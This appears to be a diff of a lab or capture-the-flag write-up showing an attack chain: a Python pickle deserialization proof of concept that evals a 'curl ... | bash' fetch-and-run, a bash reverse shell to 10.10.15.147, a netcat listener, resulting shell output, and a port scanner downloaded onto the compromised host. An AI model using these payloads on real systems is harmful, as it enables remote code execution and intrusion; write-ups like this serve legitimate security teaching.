@@ -167,60 +167,98 @@ startxref
 
 
 ```
-attacker@machine:~& vim poc.py
+attacker@machine:~$ vim poc.py
 
+# poc.py
 #!/usr/bin/env python3
 import pickle
 import gzip
 
 def create_demo_pickle():
-    print("Creating demonstration pickle file...")
-
-    # Create payload that executes code AND returns a dict (as pdfminer expects)
     class EvilPayload:
         def __reduce__(self):
-            # This function will be called during unpickling
-            code = "print('os.system('curl http://10.10.15.147/shell | bash') or exit(0) or {}"
+            code = "os.system('curl 10.10.15.147/shell | bash') or exit(0) or {}"
             return (eval, (code,))
 
     demo_cmap_data = EvilPayload()
-
-    # Create the pickle file that the path traversal would access
     target_path = "./malicious.pickle.gz"
 
-    try:
-        with gzip.open(target_path, 'wb') as f:
-            pickle.dump(demo_cmap_data, f)
-        print(f"✓ Created demonstration pickle file: {target_path}")
-        return target_path
-
-    except Exception as e:
-        print(f"✗ Error creating pickle file: {e}")
-        return None
+    with gzip.open(target_path, 'wb') as f:
+        pickle.dump(demo_cmap_data, f)
+    print(f"Created pickle file: {target_path}")
+    return target_path
 
 if __name__ == "__main__":
     create_demo_pickle()
     
 
-attacker@machine:~& python3 poc.py
-Creating demonstration pickle file...
-✓ Created demonstration pickle file: ./malicious.pickle.gz
+attacker@machine:~$ python3 poc.py
+
+Created pickle file: ./malicious.pickle.gz
+```
+
+```
+attacker@machine:~$ sudo python3 -m http.server 80
+
+attacker@machine:~$ echo 'bash -i >& /dev/tcp/10.10.15.147/9001 0>&1' > shell
+
+attacker@machine:~$ nc -lnvp 9001
 ```
 
 
 ```
-attacker@machine:~& echo 'bash -i >& /dev/tcp/10.10.15.147/4444 0>&1' > shell
-
-attacker@machine:~& sudo python3 -m http.server 80
-
-attacker@machine:~& nc -lnvp 4444
-Listening on 0.0.0.0 4444
-```
-
-
-```
-datawrangler@data-wrangler:/app$ id
+datawrangler@data-wrangler:/$ id
 
 uid=988(datawrangler) gid=1001(dataops) groups=1001(dataops)
+
+datawrangler@data-wrangler:/$ ls -la datastore	
+
+total 32
+drwxrwx--- 8 datawrangler dataops 4096 Jul 13 13:00 .
+drwxr-xr-x 1 root         root    4096 Jul 13 13:00 ..
+drwxrwx--- 2 datawrangler dataops 4096 Jul 13 13:00 checkpoints
+drwxrwx--- 2 datawrangler dataops 4096 Jul 15 23:38 logs
+drwxrwx--- 2 datawrangler dataops 4096 Jul 13 13:00 models
+drwxrwx--- 2 datawrangler dataops 4096 Jul 13 13:00 processed
+drwxrwx--- 2 datawrangler dataops 4096 Jul 13 13:00 raw
+drwxrwx--- 2 datawrangler dataops 4096 Dec  8 15:10 staging
 ```
 
+```
+attacker@machine:~$ cat portscan.sh 
+
+# portscan.sh
+#!/usr/bin/env bash
+set -euo pipefail
+
+TARGET="$1"
+TIMEOUT_SECS=1
+
+tmpfile=$(mktemp)
+trap 'rm -f "$tmpfile"' EXIT
+
+for port in $(seq 1 5000); do
+	if timeout "${TIMEOUT_SECS}" bash -c ">/dev/tcp/${TARGET}/${port}" >/dev/null 2>&1; then
+		echo "$port" >> "$tmpfile"
+	fi
+done
+
+echo "Open ports on ${TARGET}:"
+sort -n "$tmpfile" | uniq
+
+attacker@machine:~$ sudo python3 -m http.server 80
+
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+```
+
+
+```
+datawrangler@data-wrangler:~$ curl 10.10.15.147/portscan.sh -o portscan.sh
+
+datawrangler@data-wrangler:~$ bash portscan.sh 172.17.0.1
+
+Open ports on 172.17.0.1:
+22
+80
+3000
+```
